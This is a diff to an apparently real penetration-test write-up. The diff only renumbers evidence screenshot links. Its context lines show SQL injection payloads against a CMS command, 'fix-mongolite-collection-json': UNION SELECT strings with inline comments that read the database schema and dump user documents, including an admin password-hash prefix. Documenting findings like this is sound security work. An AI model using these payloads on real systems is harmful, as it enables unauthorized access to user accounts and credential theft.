@@ -83,6 +83,8 @@ Response confirmed the injected marker string was echoed back as a "malformed" r
 {"command":"tower system:fix-mongolite-collection-json accounts users;SELECT/**/'PIVOT_TEST_9f2c'--"}
 ```
 
+![Response error](../evidence/image4.png)
+
 Response: "Database 'accounts.sqlite' not found!", confirms the database argument is validated, bounding this injection to explicitly valid .sqlite files.
 
 ### Step 4: Retrieve schema for users
@@ -91,7 +93,7 @@ Response: "Database 'accounts.sqlite' not found!", confirms the database argumen
 {"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,sql/**/FROM/**/sqlite_master/**/WHERE/**/name='users'--"}
 ```
 
-![User Schema](../evidence/image4.png)
+![User Schema](../evidence/image5.png)
 
 Returned: CREATE TABLE \users` ( id INTEGER PRIMARY KEY AUTOINCREMENT, document TEXT )`.
 
@@ -102,7 +104,7 @@ Returned: CREATE TABLE \users` ( id INTEGER PRIMARY KEY AUTOINCREMENT, document 
 {"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,document/**/FROM/**/users--"}
 ```
 
-![User Document](../evidence/image5.png)
+![User Document](../evidence/image6.png)
 
 Returned: "Scanned 3 rows. No malformed JSON found.", rows were read, but suppressed because the data is valid JSON (see Section 4).
 
@@ -113,7 +115,7 @@ Returned: "Scanned 3 rows. No malformed JSON found.", rows were read, but suppre
 {"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,document||'x'/**/FROM/**/users--"}
 ```
 
-![User Document](../evidence/image6.png)
+![Response text](../evidence/image7.png)
 
 Returned all 3 user documents (first 100 characters each), including:
 ```
@@ -122,8 +124,6 @@ Returned all 3 user documents (first 100 characters each), including:
 {"active":true,"user":"user","email":"user@cockpit.local","role":"member","theme":"auto","i18n":"en"...
 ```
 This confirms retrieval of the bcrypt password hash prefix for the admin account, and confirms all three test accounts' documents are fully readable this way.
-
-![User Document](../evidence/image7.png)
 
 
 
